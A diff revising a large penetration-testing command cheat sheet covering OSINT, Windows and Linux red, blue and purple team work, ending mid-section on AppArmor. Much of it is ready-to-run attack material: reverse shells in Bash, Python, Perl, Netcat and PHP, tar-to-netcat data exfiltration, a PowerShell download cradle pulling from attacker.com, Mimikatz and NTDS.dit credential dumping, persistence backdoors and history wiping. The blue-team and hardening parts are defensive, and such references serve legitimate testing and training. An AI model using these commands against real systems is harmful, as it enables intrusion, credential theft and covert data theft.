@@ -16,25 +16,25 @@ More than 400 commands in short groups, with a note on what each group is for. T
 
 ## OSINT
 
-### Domain & DNS Reconnaissance
+### Domains and DNS
 
-**WHOIS Domain Lookup**
+**WHOIS**
 ```bash
 whois example.com
 whois -h whois.arin.net 192.168.1.1
 ```
-Retrieve domain registration information including registrar, admin contact, technical contact, creation/expiry dates, and nameserver information.
+Who registered a name, when, through which registrar, and its name servers. The contact details are usually hidden now.
 
-**DNS lookups with nslookup**
+**DNS with nslookup**
 ```bash
 nslookup example.com
 nslookup -type=MX example.com
 nslookup -type=NS example.com
-nslookup domain.com 8.8.8.8
+nslookup example.com 8.8.8.8
 ```
-Perform DNS name resolution. Query specific record types (A, AAAA, CNAME, MX, NS, TXT).
+The address of a name, or its mail and name servers, from your own DNS server or from one you choose.
 
-**DNS queries with dig**
+**DNS with dig**
 ```bash
 dig example.com
 dig example.com +short
@@ -45,32 +45,32 @@ dig example.com +stats
 ```
 Ask a DNS server directly, follow the answer down from the root servers, or show how long the query took.
 
-**Reverse DNS Lookup**
+**Name of an address**
 ```bash
 dig -x 192.168.1.100
 nslookup 192.168.1.100
 host 192.168.1.100
 ```
-Find hostname associated with IP address using PTR records. Useful for identifying infrastructure.
+The PTR record of an address, which often says whose machine it is or what it does.
 
-**DNS Zone Transfer**
+**Zone transfer**
 ```bash
 dig @ns1.example.com example.com AXFR
 dig @ns.example.com example.com AXFR
 nslookup -type=AXFR example.com ns1.example.com
 ```
-Attempt DNS zone transfer to download entire zone file. Often blocked by modern DNS servers but reveals complete infrastructure when successful.
+Asks a name server for its whole zone. Most refuse, and one that does not has given away the full list of names.
 
-**Subdomain Enumeration**
+**Subdomains**
 ```bash
 dig *.example.com +short
 for sub in www mail ftp admin test dev staging; do dig $sub.example.com +short; done
 ```
-Discover subdomains. Reveals development, staging, admin, and internal services.
+Tries common names one by one. The first line shows whether the domain answers for any name at all.
 
-### Google Dorking & Search Engine Operators
+### Search engines
 
-**Document Discovery**
+**Documents on a site**
 ```bash
 site:example.com filetype:pdf
 site:example.com filetype:doc
@@ -78,9 +78,9 @@ site:example.com filetype:xls
 site:example.com filetype:xlsx
 site:example.com filetype:ppt
 ```
-Find specific document types on target website. Reveals sensitive reports, presentations, spreadsheets.
+Files that Google has read on a site: reports, slides and spreadsheets, some of them never meant to be public.
 
-**Admin Page Discovery**
+**Admin and login pages**
 ```bash
 site:example.com inurl:admin
 site:example.com inurl:login
@@ -89,9 +89,9 @@ site:example.com inurl:dashboard
 site:example.com inurl:wp-admin
 site:example.com inurl:administrator
 ```
-Locate administration interfaces and control panels.
+Pages of a site whose address holds a word such as admin or login.
 
-**Sensitive File Discovery**
+**Backups and configuration files**
 ```bash
 site:example.com inurl:backup
 site:example.com inurl:config
@@ -100,9 +100,9 @@ site:example.com inurl:cache
 site:example.com filetype:sql
 site:example.com filetype:bak
 ```
-Find backup files, configuration files, and database exports.
+Backups, settings and database exports that were left within reach of the web server.
 
-**Exposed Credentials**
+**Passwords and keys on a site**
 ```bash
 site:example.com password:
 site:example.com api_key:
@@ -110,36 +110,36 @@ site:example.com secret:
 site:example.com token:
 site:example.com username:
 ```
-Search for accidentally exposed credentials and secrets in search engine cache.
+Words that stand beside a password or a key in a page that Google has kept.
 
-**GitHub Secrets Hunting**
+**Passwords and keys on GitHub**
 ```bash
 site:github.com example.com password
 site:github.com example.com api_key
 site:github.com "company name" secret
 site:github.com organization credentials
 ```
-Find exposed secrets, API keys, and credentials in public GitHub repositories.
+The same words in public code. A key found this way has to be replaced, because deleting the file leaves it in the history.
 
-### Personnel & Social Engineering
+### People and companies
 
-**LinkedIn Employee Discovery**
+**Employees on LinkedIn**
 ```bash
 site:linkedin.com "Example Corporation"
 site:linkedin.com example.com
 site:linkedin.com "company" location:"City, Country"
 ```
-Identify employees, job titles, departments, and organizational structure.
+Names and job titles of the people who work at a company.
 
-**Twitter & Social Media**
+**Social networks**
 ```bash
 site:twitter.com "Example Corp" employee
 site:facebook.com example.com
 site:instagram.com example.com
 ```
-Find social media presence and employee information through social networks.
+Accounts of a company and of the people who say they work there.
 
-**Email Address Discovery**
+**Email addresses**
 ```bash
 site:example.com @example.com
 site:example.com email:
@@ -147,81 +147,81 @@ site:example.com contact:
 ```
 Find the addresses a company publishes and the pattern they follow.
 
-**Public Information**
+**Company records**
 ```bash
 site:linkedin.com example.com OR "Example Corporation"
 site:crunchbase.com "Example Corporation"
 site:bloomberg.com "Example Corporation"
 ```
-Gather corporate information from public databases.
+What public directories say about a company, its owners and its investors.
 
-### SSL/TLS Certificate Analysis
+### Certificates
 
-**SSL Certificate Information**
+**Certificate of a server**
 ```bash
 openssl s_client -connect example.com:443 -showcerts
 openssl s_client -connect example.com:443 -showcerts < /dev/null
 ```
-Retrieve SSL certificate details including CN, SANs, issuer, validity period, fingerprint. Can reveal additional subdomains.
+The names a certificate covers, who issued it and when it ends. The list of names can hold subdomains you did not know.
 
-**Certificate Transparency Search**
+**Certificate logs**
 ```bash
 curl 'https://crt.sh/?q=%.example.com&output=json'
 curl 'https://crt.sh/?q=example.com&output=json'
 ```
-Query Certificate Transparency logs to find all SSL certificates issued to domain.
+Every certificate issued for a domain, from the public transparency logs.
 
-**Subdomain Discovery via Certificates**
+**Subdomains in certificates**
 ```bash
 curl 'https://censys.io/api/v1/search/certificates' -d '{"query":"example.com"}'
 ```
-Find subdomains through certificate SANs (Subject Alternative Names).
+The same search in Censys, which needs an account.
 
-### Historical Data & Archives
+### Archives
 
 **Wayback Machine**
 ```bash
 curl 'https://archive.org/wayback/available?url=example.com&output=json'
 curl 'https://web.archive.org/web/20200101000000*/example.com'
 ```
-Find historical website versions, identify past technologies, reveal removed pages and legacy systems.
+Earlier versions of a site, with pages and technology it no longer uses.
 
-**Internet Archive API**
+**Internet Archive**
 ```bash
 curl -s 'https://archive.org/advancedsearch.php?q=domain:example.com&fl=identifier&output=json'
 ```
-Query Internet Archive for cached versions of website.
+What the archive holds for a domain, as JSON.
 
-### Network Intelligence
+### Addresses and networks
 
-**IP Address Information**
+**About an address**
 ```bash
 whois 8.8.8.8
 curl 'https://ipinfo.io/8.8.8.8'
 curl 'https://api.abuseipdb.com/api/v2/check?ipAddress=8.8.8.8'
 ```
-Get IP geolocation, ISP, organization, and abuse history.
+The network an address belongs to, where it is thought to be, and the reports of abuse against it.
 
-**ASN Lookup**
+**About a network (ASN)**
 ```bash
 whois -h whois.radb.net AS12345
 curl 'https://api.bgpview.io/asn/12345'
 ```
-Find autonomous system information and network ranges.
+Who runs a network and which address ranges it announces.
 
 ## Windows, red team
 
-### System Enumeration
+### The system
 
-**Windows Version & Build**
+**Windows version**
 ```bash
 ver
 wmic os get caption,version,buildnumber
 systeminfo | findstr /B /C:"OS"
 ```
-Get Windows OS version and build number for vulnerability targeting.
+The version and build, which say what the host is missing.
 
-**System Information**
+**System information**
 ```bash
 systeminfo
 systeminfo /s TARGET /u DOMAIN\USER /p PASSWORD
@@ -229,24 +229,24 @@ wmic computersystem get Name,Domain,Manufacturer
 ```
 Hardware, system version, updates and network configuration of the host.
 
-**Installed Patches**
+**Installed updates**
 ```bash
 wmic qfe list
 wmic qfe list brief /format:csv
 Get-HotFix -ComputerName TARGET
 ```
-Identify missing patches and security updates for exploitation.
+The updates that are in place. What is not in the list may still be open.
 
-**Running Processes**
+**Running processes**
 ```bash
 tasklist /v
 tasklist /v /s TARGET
 Get-Process | Select-Object Name,Id,WorkingSet
 wmic process list full
 ```
-Enumerate all running processes to identify targets for injection or privilege escalation.
+What is running, and under which account.
 
-**User Enumeration**
+**Users and groups**
 ```bash
 whoami
 whoami /all
@@ -254,436 +254,436 @@ whoami /user /groups /priv /fo list
 net user
 net user /domain
 ```
-Identify current user, privileges, and group membership.
+The current user, their groups and privileges, then the users of the host and of the domain.
 
-**Administrator Account Discovery**
+**Administrators**
 ```bash
 net localgroup Administrators
 net group "Domain Admins" /domain
 net group "Enterprise Admins" /domain
 ```
-List local and domain administrators for targeting.
+Members of the local and domain groups that control everything.
 
-### Active Directory Enumeration
+### Active Directory
 
-**Domain Information**
+**The domain**
 ```bash
 nltest /domain_trusts
 nltest /dclist:DOMAIN
 net group "Domain Controllers" /domain
 ```
-Enumerate domain trusts, controllers, and relationships.
+The domain controllers, and the other domains this one trusts.
 
-**User & Group Enumeration**
+**Users and groups of the domain**
 ```bash
 net user /domain
 net group /domain
 net group "Domain Users" /domain
 net localgroup "Remote Desktop Users"
 ```
-List domain users, groups, and special group members.
+The users and groups of the domain, and who may use Remote Desktop.
 
-**Computer Enumeration**
+**Computers of the domain**
 ```bash
 net view
 net view /domain
 Get-ADComputer -Filter *
 ```
-Discover other computers on domain.
+The other computers this one can see.
 
-### Network Configuration
+### Network settings
 
-**Network Interfaces**
+**Network adapters**
 ```bash
 ipconfig
 ipconfig /all
 ipconfig /all | findstr /C:"IPv4" /C:"DNS"
 ```
-Display network adapter configuration, IP addresses, DNS settings.
+Adapters, addresses and DNS servers.
 
-**Active Connections**
+**Connections**
 ```bash
 netstat -ano
 netstat -ano -p tcp
 netstat -ano -p udp
 Get-NetTCPConnection -State Established
 ```
-List all active connections with associated PIDs for identification.
+Each connection with the number of the process that opened it.
 
-**Listening Services**
+**Listening ports**
 ```bash
 netstat -an | findstr LISTENING
 netstat -ano -p tcp | findstr LISTENING
 ss -tulpn
 ```
-Identify all listening services and exposed ports.
+The ports that wait for a connection. `ss` is the Linux command.
 
-**Routing Table**
+**Routes**
 ```bash
 route print
 route print -4
 route print -6
 Get-NetRoute
 ```
-Display system routing configuration for network mapping.
+Where the host sends its traffic, which shows the other networks it can reach.
 
-**ARP Cache**
+**Neighbours (ARP)**
 ```bash
 arp -a
 arp -a -N 192.168.1.100
 Get-NetNeighbor
 ```
-Show MAC address to IP mappings on local network.
+The machines this one has spoken to on the local network.
 
-**DNS Cache**
+**Names looked up lately**
 ```bash
 ipconfig /displaydns
 Get-DnsClientCache
 ```
-Display cached DNS entries revealing previously accessed sites.
+The DNS cache, which shows the sites the host has reached.
 
-### Registry & Configuration
+### Registry and installed software
 
-**Registry Query**
+**Reading the registry**
 ```bash
 reg query HKLM\Software
 reg query HKCU\Software
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion"
 ```
-Search registry for sensitive data, credentials, software inventory.
+Installed software and system settings, as the registry keeps them.
 
-**Stored Credentials**
+**Saved passwords**
 ```bash
 reg query "HKCU\Software\Microsoft\Windows NT\CurrentVersion\PasswordVault"
 cmdkey /list
 vault.exe list
 ```
-Enumerate stored credentials and password vaults.
+Accounts that Windows has been asked to remember.
 
-**System Configuration**
+**Installed programs**
 ```bash
 wmic product list
 wmic product list brief
 Get-WmiObject -Class Win32_Product
 ```
-List installed applications and software.
+What was installed, and in which version.
 
-### Privilege Escalation Enumeration
+### Where privileges are weak
 
-**Current Privileges**
+**Privileges of the user**
 ```bash
 whoami /priv
 whoami /priv /fo list
 Get-Process -Name powershell -IncludeUserName
 ```
-Check enabled privileges for exploitation opportunities (SeImpersonate, SeTcbPrivilege, etc).
+The rights the current user holds. SeImpersonate and SeDebug matter most.
 
-**UAC Status**
+**Is UAC on**
 ```bash
 REG QUERY HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System /v EnableLUA
 Get-ItemProperty Registry::HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\System
 ```
-Check UAC status for bypass opportunities.
+Whether Windows asks before a program runs as administrator.
 
-**File Permissions**
+**Permissions of a file**
 ```bash
 icacls C:\Windows\System32\drivers\etc\hosts
 icacls "C:\Program Files"
 Get-Acl "C:\Users"
 ```
-Check file permissions for weak access controls.
+Who may change a file or a folder that should be closed.
 
-**Service Paths**
+**Service paths**
 ```bash
 wmic service get name,pathname | findstr /v "C:\Windows"
 Get-WmiObject win32_service | Where-Object {$_.pathname -notmatch 'System32'} | Select pathname
 ```
-Find unquoted service paths for exploitation.
+Services outside the Windows folder. A path with a space and no quotes can start the wrong program.
 
-**DLL Hijacking Opportunities**
+**Missing DLL files**
 ```bash
 where /q wlbsctrl
 Dependency Walker (depends.exe)
 Process Monitor
 ```
-Identify missing DLLs in search path for hijacking.
+Libraries that a program looks for and does not find. The last two are tools with a window.
 
-### Persistence Installation
+### Persistence
 
-**RUN Registry Key**
+**Run key**
 ```bash
 reg ADD HKCU\Software\Microsoft\Windows\CurrentVersion\Run /V TaskName /t REG_SZ /D C:\payload.exe /f
 reg ADD HKLM\Software\Microsoft\Windows\CurrentVersion\Run /V Service /t REG_SZ /D C:\payload.exe /f
 ```
-Add persistence via HKCU/HKLM Run keys. Executes at every user/system login.
+A program that starts each time the user, or anyone, logs on. It is the first place a defender looks.
 
-**Scheduled Task**
+**Scheduled task**
 ```bash
 schtasks /Create /F /SC MINUTE /MO 5 /TN Maintenance /TR "cmd /c whoami > C:\temp\output.txt"
 schtasks /Create /F /SC DAILY /ST 09:00 /TN BackupTask /TR C:\payload.exe
 schtasks /Create /F /SC ONLOGON /TN UserTask /TR powershell.exe /RU SYSTEM
 ```
-Create scheduled tasks for recurring execution.
+A program that runs every few minutes, every day or at logon. The creation is event 4698.
 
-**Windows Service**
+**Service**
 ```bash
 sc create ServiceName binpath= "C:\payload.exe" start= auto depend= tcpip
 sc start ServiceName
 sc query ServiceName
 ```
-Install persistent Windows service running at boot with SYSTEM privileges.
+A program that starts with Windows, before anyone logs on. The creation is event 7045.
 
-**Startup Folder**
+**Startup folder**
 ```bash
 copy payload.exe "%appdata%\Microsoft\Windows\Start Menu\Programs\Startup\"
 copy payload.vbs "%appdata%\Microsoft\Windows\Start Menu\Programs\Startup\"
 ```
-Add executable to startup folder for user login persistence.
+A file in this folder opens when the user logs on.
 
-**WMI Event Subscription**
+**WMI subscription**
 ```bash
 wmic /NAMESPACE:"\\root\subscription" PATH __EventFilter CREATE Name="Persistence",EventNamespace="root\cimv2",QueryLanguage="WQL",Query="SELECT * FROM __InstanceModificationEvent WHERE TargetInstance ISA 'Win32_PerfFormattedData' AND TargetInstance.Name='PerfOS'"
 ```
-Create WMI event subscriptions for persistence.
+A filter that waits for a change in the system. A consumer has to be bound to it before it does anything.
 
-### Privilege Escalation Exploitation
+### Gaining privileges
 
-**Token Impersonation**
+**Tokens of other users, in Meterpreter**
 ```bash
 use incognito
 list_tokens -u
 impersonate_token DOMAIN\\USER
 steal_token PID
 ```
-Steal and impersonate user authentication tokens.
+Takes the identity of a user who is logged on to the same host.
 
-**Privilege Escalation (Metasploit)**
+**Become SYSTEM, in Meterpreter**
 ```bash
 getsystem
 getsystem -t 1
 getsystem -t 2
 getsystem -t 3
 ```
-Escalate to SYSTEM privileges using multiple techniques.
+Tries one technique after another, or the one you number.
 
-**UAC Bypass**
+**Around UAC**
 ```bash
 fodhelper.exe
 eventvwr.exe
 computerdefaults.exe
 sdclt.exe
 ```
-Bypass User Access Control using various Windows utilities.
+Windows programs that run as administrator without asking. UAC set to always notify stops most of them.
 
-**DLL Injection**
+**Code in another process**
 ```bash
 inject PID C:\path\to\payload.dll
 reflective_inject PID C:\path\to\payload.dll
 ```
-Inject DLL into running process for code execution.
+Loads a library into a process that is already running.
 
-**Process Migration**
+**Move to another process, in Meterpreter**
 ```bash
 migrate PID
 migrate -N explorer.exe
 ```
-Move payload to different process for evasion.
+Moves the session into a process that will stay open.
 
-### Credential Dumping
+### Stored passwords and hashes
 
-**Windows Credential Manager**
+**Credential Manager**
 ```bash
 cmdkey /list
 vaultcmd /list
 dpapi.exe /in:"C:\path\to\credential"
 ```
-Extract stored Windows credentials.
+The entries Windows keeps for the user.
 
-**LSASS Dump**
+**Passwords in memory, in Mimikatz**
 ```bash
 sekurlsa::logonpasswords
 sekurlsa::msv
 sekurlsa::kerberos
 sekurlsa::tspkg
 ```
-Dump credentials from LSASS process memory using Mimikatz.
+Reads the passwords and hashes of the users who are logged on. Credential Guard is there to stop it.
 
-**SAM Registry Hive**
+**SAM and SYSTEM hives**
 ```bash
 reg save HKLM\sam C:\sam.bak
 reg save HKLM\system C:\system.bak
 ```
-Extract SAM and SYSTEM hives for offline password cracking.
+The two files that hold the hashes of the local accounts.
 
-**NTDS.dit Dumping**
+**Database of the domain (NTDS.dit)**
 ```bash
 ntdsutil "ifm" "create full C:\temp" quit quit
 vssadmin list shadows
 copy "\\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\windows\ntds\ntds.dit" C:\ntds.dit
 ```
-Extract Active Directory database.
+A copy of the file that holds the hash of every account in the domain. It can only be taken on a domain controller.
 
-### Lateral Movement
+### Moving to other machines
 
-**Windows Remote Management (WinRM)**
+**WinRM**
 ```bash
 winrs -r:TARGET -u:DOMAIN\USER -p:PASSWORD cmd /c whoami
 winrs -r:TARGET -u:DOMAIN\USER -p:PASSWORD powershell "Get-Process"
 ```
-Execute commands remotely via WinRM.
+Runs a command on another machine through Windows Remote Management.
 
 **PsExec**
 ```bash
 psexec \\TARGET -u DOMAIN\USER -p PASSWORD cmd
 psexec \\TARGET -s cmd
 ```
-Execute programs remotely (requires SMB access).
+Runs a command on another machine over SMB. It leaves a service behind it in the log, event 7045.
 
-**Pass-the-Hash**
+**Pass the hash**
 ```bash
 sekurlsa::pth /user:Administrator /domain:DOMAIN /ntlm:HASH /run:cmd
 invoke-wmimethod -path win32_process -name create -argumentlist "cmd /c whoami > C:\temp\output.txt" -computername TARGET -credential $cred
 ```
-Authenticate using NTLM hash instead of plaintext password.
+Uses the hash of a password in its place, where NTLM is still accepted.
 
 **Kerberoasting**
 ```bash
 GetUserSPNs.ps1 -Domain DOMAIN -SamAccountName USER
 Invoke-Kerberoast
 ```
-Request and crack service account credentials.
+Asks for the tickets of service accounts. Those with a weak password can then be cracked away from the network.
 
 ## Windows, blue team
 
-### System Monitoring
+### Watching the system
 
-**Event Log Analysis**
+**Event logs**
 ```bash
 Get-EventLog -LogName System -Newest 100
 Get-EventLog -LogName Security -InstanceId 4688
 wevtutil qe Security /c:10
 ```
-Monitor system and security event logs for suspicious activity.
+The latest system events, new processes (4688) and security events.
 
-**Process Monitoring**
+**Processes**
 ```bash
 Get-Process | Where-Object {$_.ProcessName -like "*pwsh*"}
 Tasklist /v /fo list | find /i "powershell"
 wmic process list brief where name="cmd.exe"
 ```
-Identify suspicious processes and command-line executions.
+Shells that are open and the commands that started them.
 
-**Network Connection Monitoring**
+**Connections**
 ```bash
 Get-NetTCPConnection -State Established
 netstat -ano | findstr ESTABLISHED
 ```
-Monitor active network connections for C2 communication.
+Which process is talking to which address.
 
-**Registry Monitoring**
+**Programs that start at logon**
 ```bash
 Get-ItemProperty HKCU:\Software\Microsoft\Windows\CurrentVersion\Run
 Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Run
 ```
-Monitor registry for persistence mechanisms.
+The two Run keys, for the user and for the machine.
 
-### Security Configuration
+### Security settings
 
-**Firewall Configuration**
+**Windows Firewall**
 ```bash
 netsh advfirewall show allprofiles
 netsh advfirewall firewall add rule name="Block Port" dir=out action=block localport=4444 protocol=tcp
 ```
-Configure and monitor Windows firewall rules.
+The state of each profile, and a rule that stops one port.
 
 **User Account Control**
 ```bash
 reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System
 powershell "Get-ItemProperty REGISTRY::HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Policies\System"
 ```
-Ensure UAC is properly configured and enabled.
+Whether UAC is on, and how strict it is.
 
-**Account Policies**
+**Password policy**
 ```bash
 net accounts
 net accounts /domain
 gpresult /h report.html
 ```
-Review password policies and account lockout settings.
+Length, age and lockout of passwords, and a report of the policies that reached this computer.
 
-**Audit Policy Configuration**
+**Audit policy**
 ```bash
 auditpol /get /category:*
 auditpol /set /category:Object_Access /success:enable /failure:enable
 ```
 Choose which events Windows records.
 
-### Threat Detection
+### Signs of an attack
 
-**Detect Lateral Movement**
+**New accounts and logons**
 ```bash
 Get-EventLog -LogName Security -InstanceId 4720,4722,4624
 ```
-Identify suspicious account creation and logon events.
+Accounts created (4720) or enabled (4722), beside successful logons (4624).
 
-**Detect Privilege Escalation**
+**Privileges in new processes**
 ```bash
 Get-EventLog -LogName Security -InstanceId 4688 | Where-Object {$_.Message -like "*SeDebugPrivilege*"}
 ```
-Monitor for privilege escalation attempts.
+New processes (4688) whose event names the privilege that lets one program read another.
 
-**Detect Persistence**
+**Persistence**
 ```bash
 Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Run
 Get-ScheduledTask | Where-Object {$_.Principal.UserId -eq "SYSTEM"}
 ```
-Identify unauthorized persistence mechanisms.
+Programs that start at logon, and scheduled tasks that run as SYSTEM.
 
-**Detect Data Exfiltration**
+**Data that leaves**
 ```bash
-Get-NetTCPConnection -State Established | Where-Object {$_.RemotePort -ne 443,80,53}
+Get-NetTCPConnection -State Established | Where-Object {$_.RemotePort -notin 443,80,53}
 ```
-Monitor for unexpected outbound connections.
+Open connections to ports other than web and DNS.
 
 ## Windows, purple team
 
-### Attack Simulation & Validation
+### Testing the detection
 
-**Simulate Lateral Movement**
+**Logons on many machines**
 ```bash
 crackmapexec smb 192.168.1.0/24 -u user -p password
 impacket-wmiexec -codec utf-8 DOMAIN/USER:PASSWORD@TARGET
 ```
-Simulate lateral movement for defense validation.
+One account tried across a network. The logs should show it as 4624 or 4625 on every machine.
 
-**Test Detection Capability**
+**A download in PowerShell**
 ```bash
 cmd /c powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://attacker.com/ps.ps1')"
 ```
-Test if defenses detect common attack patterns.
+A common first step of an attack. Script block logging (4104) should record it.
 
-**Verify Incident Response**
+**A new administrator**
 ```bash
 net user TestAttacker /add
 net localgroup Administrators TestAttacker /add
 schtasks /create /tn TestTask /tr "cmd /c whoami" /sc onlogon
 ```
-Verify incident response procedures work correctly.
+An account, its place among the administrators and a task: events 4720, 4732 and 4698. Delete all three when you finish.
 
 ## Linux, red team
 
-### System Enumeration
+### The system
 
-**OS & Kernel Information**
+**Kernel and distribution**
 ```bash
 uname -a
 cat /etc/os-release
 cat /etc/issue
 uname -r | cut -d. -f1-2
 ```
-Get Linux kernel version and distribution for exploit targeting.
+The kernel and the distribution, which say what the host is missing.
 
-**System Information**
+**System information**
 ```bash
 cat /proc/version
 hostnamectl
@@ -691,7 +691,7 @@ dmidecode
 ```
 Distribution, kernel and hardware of the host.
 
-**CPU & Memory**
+**Processor and memory**
 ```bash
 lscpu
 cat /proc/cpuinfo | grep processor | wc -l
@@ -700,149 +700,149 @@ cat /proc/meminfo
 ```
 CPU architecture and memory configuration.
 
-**User Enumeration**
+**Users**
 ```bash
 whoami
 id
 cat /etc/passwd
 awk -F: '{print $1}' /etc/passwd | sort
 ```
-List all system users and identify human vs service accounts.
+The accounts of the host. Most of those with a number under 1000 belong to services.
 
-**Group Enumeration**
+**Groups**
 ```bash
 groups
 cat /etc/group
 getent group
 ```
-Identify group membership and special groups.
+The groups of the user and of the host. Members of `docker` or `disk` can become root.
 
-**Sudo Privileges**
+**What sudo allows**
 ```bash
 sudo -l
 sudo -l -U $USER
 sudo -l 2>&1 | grep NOPASSWD
 ```
-Check for commands executable with sudo privileges.
+The commands the user may run as root, and those that ask for no password.
 
-### Privilege Escalation
+### Gaining privileges
 
-**Kernel Exploitation**
+**Kernel**
 ```bash
 uname -r
 searchsploit kernel $(uname -r)
 /tmp/kernel_exploit
 ```
-Search for and exploit kernel vulnerabilities.
+The kernel version, and the public exploits written for it. Some of them stop the machine.
 
-**SUID Binary Exploitation**
+**SUID files and capabilities**
 ```bash
 find / -perm -4000 -type f 2>/dev/null
 find / -perm -4000 -type f -exec ls -la {} \;
 getcap -r / 2>/dev/null
 ```
-Identify and exploit SUID binaries and capabilities.
+Programs that run with the rights of their owner, whoever starts them.
 
-**Sudo Abuse**
+**A loose sudo rule**
 ```bash
 sudo -l | grep NOPASSWD
 sudo /usr/bin/python -c 'import pty; pty.spawn("/bin/bash")'
 sudo /bin/bash
 ```
-Exploit misconfigured sudo entries.
+A program that sudo allows and that can open a shell.
 
-**Cron Job Poisoning**
+**Cron jobs**
 ```bash
 crontab -l
 for user in $(cut -f1 -d: /etc/passwd); do crontab -u $user -l 2>/dev/null; done
 cat /etc/cron.d/*
 ```
-Identify and exploit writable cron scripts.
+What runs on a schedule. A script that others can write to runs as its owner.
 
-**Weak File Permissions**
+**Files anyone can write to**
 ```bash
 find / -perm -002 -type f 2>/dev/null
 find / -writable -type f 2>/dev/null
 ```
-Exploit world-writable files for privilege escalation.
+Files whose permissions let any user change them.
 
 ### Persistence
 
-**SSH Key Injection**
+**SSH key**
 ```bash
 mkdir -p ~/.ssh
 echo "attacker_public_key" >> ~/.ssh/authorized_keys
 chmod 600 ~/.ssh/authorized_keys
 ```
-Add SSH key for persistent backdoor access.
+A key added to an account opens it without a password. Watch `authorized_keys` for changes.
 
-**Cron Job Installation**
+**Cron job**
 ```bash
 crontab -e
 (crontab -l 2>/dev/null; echo "*/5 * * * * /usr/bin/python /tmp/backdoor.py") | crontab -
 ```
-Create cron job for recurring command execution.
+A command that runs again every few minutes.
 
-**Webshell Installation**
+**Web shell**
 ```bash
 cp /tmp/shell.php /var/www/html/
 php -r '$sock=fsockopen("IP",PORT);exec("/bin/bash -i <&3 >&3 2>&3");'
 ```
-Install web-based backdoor for persistent access.
+A page on the web server that takes commands.
 
-**Service Modification**
+**Service**
 ```bash
 systemctl edit service-name
 /etc/init.d/service-name modify
 ```
-Modify systemd services for persistence.
+A change to a service that starts with the system.
 
-### Post-Exploitation
+### After access
 
-**Reverse Shell - Bash**
+**Reverse shell in Bash**
 ```bash
 bash -i >& /dev/tcp/192.168.1.100/4444 0>&1
 /bin/bash -c 'bash -i >& /dev/tcp/192.168.1.100/4444 0>&1'
 ```
-Interactive bash reverse shell for remote access.
+The host connects back and hands over a shell.
 
-**Reverse Shell - Python**
+**Reverse shell in Python**
 ```bash
 python -c 'import socket,subprocess,os;s=socket.socket();s.connect(("192.168.1.100",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
 python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("IP",PORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);p=subprocess.Popen(["/bin/sh","-i"]);p.wait()'
 ```
-Python-based reverse shell.
+The same in Python 2 and in Python 3.
 
-**Reverse Shell - Netcat**
+**Reverse shell with Netcat**
 ```bash
 nc -e /bin/bash 192.168.1.100 4444
 nc -l -p 4444 -e /bin/bash
 ```
-Netcat reverse shell (if -e available).
+The same with Netcat. Many versions are built without `-e`.
 
-**Reverse Shell - Perl**
+**Reverse shell in Perl**
 ```bash
 perl -e 'use Socket;$i="192.168.1.100";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">\\&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
 ```
-Perl-based reverse shell.
+The same in Perl.
 
-**Data Exfiltration**
+**Files over the network**
 ```bash
 tar czf - /important/data | nc 192.168.1.100 4444
 tar czf - /home/user | openssl enc -aes-256-cbc -salt | nc 192.168.1.100 4444
 find / -type f -size -5M 2>/dev/null | tar czf - -T - | nc 192.168.1.100 4444
 ```
-Compress and exfiltrate data over network.
+A folder packed and sent through Netcat, plain or encrypted.
 
-**Credential Dumping**
+**Password hashes**
 ```bash
 cat /etc/shadow
 hashcat -m 1800 /etc/shadow wordlist.txt
 john --wordlist=rockyou.txt /etc/shadow
 ```
-Extract and crack password hashes.
+The hashes of the local accounts, and two tools that test them against a word list.
 
-**History Cleanup**
+**Command history**
 ```bash
 cat /dev/null > ~/.bash_history
 cat /dev/null > ~/.zsh_history
@@ -850,48 +850,48 @@ history -c
 unset HISTFILE
 export HISTFILE=/dev/null
 ```
-Remove command history for OPSEC.
+Empties the history of the shell. A log kept on another server is not touched.
 
 ## Linux, blue team
 
-### System Monitoring
+### Watching the system
 
-**Process Monitoring**
+**Processes**
 ```bash
 ps auxww
 top -b -n 1 | head -50
 ps auxww | grep -E "(bash|sh|nc|perl|python)"
 ```
-Monitor running processes for suspicious activity.
+Everything that is running, then the shells and interpreters among them.
 
-**Network Monitoring**
+**Ports and connections**
 ```bash
 netstat -tulpn
 ss -tulpn
 lsof -i -P -n
 ```
-Monitor listening ports and network connections.
+The programs that listen, and what they are connected to.
 
-**File Integrity**
+**Files that changed**
 ```bash
 tripwire --check
 aide --check
 samhain -c /etc/samhainrc --check
 ```
-Monitor for unauthorized file modifications.
+Compares the system files with a record taken when they were clean.
 
-**Log Monitoring**
+**Logs**
 ```bash
 tail -f /var/log/auth.log
 tail -f /var/log/syslog
 tail -f /var/log/secure
 grep "Failed password" /var/log/auth.log
 ```
-Monitor authentication and system logs for attacks.
+The login and system logs as they are written. Red Hat keeps logins in `secure`.
 
-### Security Hardening
+### Hardening
 
-**Firewall Configuration**
+**Firewall with UFW**
 ```bash
 ufw enable
 ufw default deny incoming
@@ -899,167 +899,167 @@ ufw allow ssh
 ufw allow 80/tcp
 ufw allow 443/tcp
 ```
-Configure UFW firewall rules.
+Closes everything that comes in except SSH and the web.
 
-**IPTables Rules**
+**Firewall with iptables**
 ```bash
 iptables -A INPUT -p tcp --dport 22 -j ACCEPT
 iptables -A INPUT -p tcp --dport 80 -j ACCEPT
 iptables -A INPUT -p tcp --dport 443 -j ACCEPT
 iptables -A INPUT -j DROP
 ```
-Configure netfilter firewall rules.
+The same with iptables. The last rule drops the rest, so add it last.
 
-**SELinux / AppArmor**
+**SELinux and AppArmor**
 ```bash
 semanage user -l
 apparmor_status
 aa-enforce /etc/apparmor.d/
